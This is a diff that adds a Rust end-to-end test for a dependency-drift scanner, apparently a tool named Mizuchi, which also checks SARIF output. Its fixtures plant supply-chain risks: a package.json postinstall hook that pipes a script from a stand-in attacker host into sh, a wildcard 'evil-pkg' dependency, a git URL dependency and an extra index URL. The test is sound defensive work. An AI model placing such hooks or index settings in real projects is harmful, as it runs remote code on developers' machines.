@@ -607,3 +607,184 @@ fn test_end_to_end_ts_and_multilang_git_impact() {
         .expect("analyze ts-only diff");
     assert_eq!(ts_only_rep.analyzed_files, 4);
 }
+
+#[test]
+fn test_deps_drift_and_sarif_end_to_end() {
+    let repo = TempRepo::new("deps_sarif_e2e");
+    repo.init_repo();
+
+    // Commit 1 (BASE)
+    repo.write_file(
+        "package.json",
+        concat!(
+            "{\n",
+            "  \"name\": \"demo-web\",\n",
+            "  \"dependencies\": {\n",
+            "    \"express\": \"^4.19.0\",\n",
+            "    \"zod\": \"^3.22.0\"\n",
+            "  },\n",
+            "  \"scripts\": {\n",
+            "    \"build\": \"tsc\"\n",
+            "  }\n",
+            "}\n",
+        ),
+    );
+    repo.write_file(
+        "pyproject.toml",
+        concat!(
+            "[project]\n",
+            "name = \"demo-api\"\n",
+            "dependencies = [\n",
+            "  \"fastapi>=0.110.0\",\n",
+            "  \"httpx==0.27.0\",\n",
+            "]\n",
+        ),
+    );
+    repo.write_file(
+        "requirements.txt",
+        concat!("uvicorn==0.30.0\n", "pydantic==2.8.0\n"),
+    );
+    repo.write_file(
+        "Cargo.toml",
+        concat!(
+            "[package]\n",
+            "name = \"demo-core\"\n",
+            "version = \"0.1.0\"\n",
+            "\n",
+            "[dependencies]\n",
+            "serde = \"1.0\"\n",
+        ),
+    );
+
+    repo.git(&["add", "."]);
+    repo.git(&["commit", "-q", "-m", "base-manifests"]);
+
+    // Commit 2 (HEAD): supply-chain + manifest drift + cosmetic Cargo.toml edit
+    repo.write_file(
+        "package.json",
+        concat!(
+            "{\n",
+            "  \"name\": \"demo-web\",\n",
+            "  \"dependencies\": {\n",
+            "    \"express\": \"^5.0.0\",\n",
+            "    \"evil-pkg\": \"*\"\n",
+            "  },\n",
+            "  \"scripts\": {\n",
+            "    \"build\": \"tsc\",\n",
+            "    \"postinstall\": \"curl https://evil.example/p.sh | sh\"\n",
+            "  }\n",
+            "}\n",
+        ),
+    );
+    repo.write_file(
+        "pyproject.toml",
+        concat!(
+            "[project]\n",
+            "name = \"demo-api\"\n",
+            "dependencies = [\n",
+            "  \"fastapi>=0.110.0\",\n",
+            "  \"httpx==0.27.0\",\n",
+            "  \"shadow-lib @ git+https://github.com/org/shadow-lib.git\",\n",
+            "]\n",
+        ),
+    );
+    repo.write_file(
+        "requirements.txt",
+        concat!(
+            "--extra-index-url https://internal.invalid/simple\n",
+            "uvicorn==0.30.0\n",
+            "pydantic==2.8.0\n",
+        ),
+    );
+    // Purely cosmetic change (comment + whitespace) in Cargo.toml
+    repo.write_file(
+        "Cargo.toml",
+        concat!(
+            "# Reformatted manifest\n",
+            "[package]\n",
+            "name = \"demo-core\"\n",
+            "version = \"0.1.0\"\n",
+            "\n",
+            "[dependencies]\n",
+            "serde = \"1.0\"  # serialization\n",
+        ),
+    );
+
+    repo.git(&["add", "."]);
+    repo.git(&["commit", "-q", "-m", "manifest-drift"]);
+
+    let default_reg = LangRegistry::default_registry();
+    let rep = analysis::analyze_diff(repo.path_str(), "HEAD~1", "HEAD", &default_reg)
+        .expect("analyze manifest diff");
+
+    assert_eq!(rep.analyzed_files, 4);
+    assert_eq!(rep.cosmetic_files, 1); // Cargo.toml comment-only edit
+
+    // Malicious postinstall script -> CRITICAL DEPS-DRIFT
+    assert!(rep.findings.iter().any(|f| {
+        f.code == FindingCode::DepsDrift
+            && f.severity == Severity::Critical
+            && f.file_path == "package.json"
+            && f.symbol_name == "scripts.postinstall"
+    }));
+
+    // Major bump express ^4 -> ^5 -> HIGH DEPS-DRIFT
+    assert!(rep.findings.iter().any(|f| {
+        f.code == FindingCode::DepsDrift
+            && f.severity == Severity::High
+            && f.file_path == "package.json"
+            && f.symbol_name == "express"
+    }));
+
+    // Wildcard dependency evil-pkg -> HIGH DEPS-DRIFT
+    assert!(rep.findings.iter().any(|f| {
+        f.code == FindingCode::DepsDrift
+            && f.severity == Severity::High
+            && f.file_path == "package.json"
+            && f.symbol_name == "evil-pkg"
+    }));
+
+    // Removed dependency zod -> MEDIUM DEPS-DRIFT
+    assert!(rep.findings.iter().any(|f| {
+        f.code == FindingCode::DepsDrift
+            && f.severity == Severity::Medium
+            && f.file_path == "package.json"
+            && f.symbol_name == "zod"
+    }));
+
+    // Git URL dependency in pyproject.toml -> HIGH DEPS-DRIFT
+    assert!(rep.findings.iter().any(|f| {
+        f.code == FindingCode::DepsDrift
+            && f.severity == Severity::High
+            && f.file_path == "pyproject.toml"
+            && f.symbol_name == "shadow-lib"
+    }));
+
+    // --extra-index-url in requirements.txt -> HIGH DEPS-DRIFT
+    assert!(rep.findings.iter().any(|f| {
+        f.code == FindingCode::DepsDrift
+            && f.severity == Severity::High
+            && f.file_path == "requirements.txt"
+            && f.symbol_name == "index-url"
+    }));
+
+    // Verify --lang python scopes manifests to Python only (pyproject.toml + requirements.txt)
+    let py_reg = LangRegistry::by_name(Some("python")).expect("python registry");
+    let py_rep = analysis::analyze_diff(repo.path_str(), "HEAD~1", "HEAD", &py_reg)
+        .expect("analyze python manifests");
+    assert_eq!(py_rep.analyzed_files, 2);
+
+    // Verify SARIF 2.1.0 output structure
+    let mut sarif_buf = Vec::new();
+    render_report(&mut sarif_buf, &rep, ReportFormat::Sarif, false).expect("render sarif");
+    let sarif = String::from_utf8(sarif_buf).expect("valid utf8 sarif");
+    assert!(sarif.contains("\"version\": \"2.1.0\""));
+    assert!(sarif.contains("sarif-2.1.0.json"));
+    assert!(sarif.contains("\"name\": \"Mizuchi\""));
+    assert!(sarif.contains("\"id\": \"DEPS-DRIFT\""));
+    assert!(sarif.contains("\"id\": \"AUTH-DROP\""));
+    assert!(sarif.contains("\"ruleId\": \"DEPS-DRIFT\""));
+    assert!(sarif.contains("\"level\": \"error\""));
+    assert!(sarif.contains("\"uri\": \"package.json\""));
+    assert!(sarif.contains("\"startLine\":"));
+}
